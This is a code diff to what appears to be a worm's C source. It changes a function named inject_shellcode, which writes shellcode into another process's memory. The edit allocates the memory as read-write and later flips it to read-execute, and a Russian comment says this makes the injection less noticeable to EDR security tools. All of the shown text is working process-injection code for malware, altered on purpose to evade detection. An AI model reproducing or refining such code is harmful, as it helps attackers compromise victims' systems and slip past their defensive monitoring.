@@ -102,10 +102,18 @@ WORM_API int inject_shellcode(DWORD pid, const unsigned char* sc, SIZE_T size) {
         FALSE, pid);
     if (!hProc) return 0;
 
-    LPVOID remote = VirtualAllocEx(hProc, NULL, size, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    // Выделяем RW, пишем, потом меняем на RX — меньше палева для EDR
+    LPVOID remote = VirtualAllocEx(hProc, NULL, size, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
     if (!remote) { CloseHandle(hProc); return 0; }
 
     if (!WriteProcessMemory(hProc, remote, sc, size, NULL)) {
+        VirtualFreeEx(hProc, remote, 0, MEM_RELEASE);
+        CloseHandle(hProc);
+        return 0;
+    }
+
+    DWORD oldProt = 0;
+    if (!VirtualProtectEx(hProc, remote, size, PAGE_EXECUTE_READ, &oldProt)) {
         VirtualFreeEx(hProc, remote, 0, MEM_RELEASE);
         CloseHandle(hProc);
         return 0;
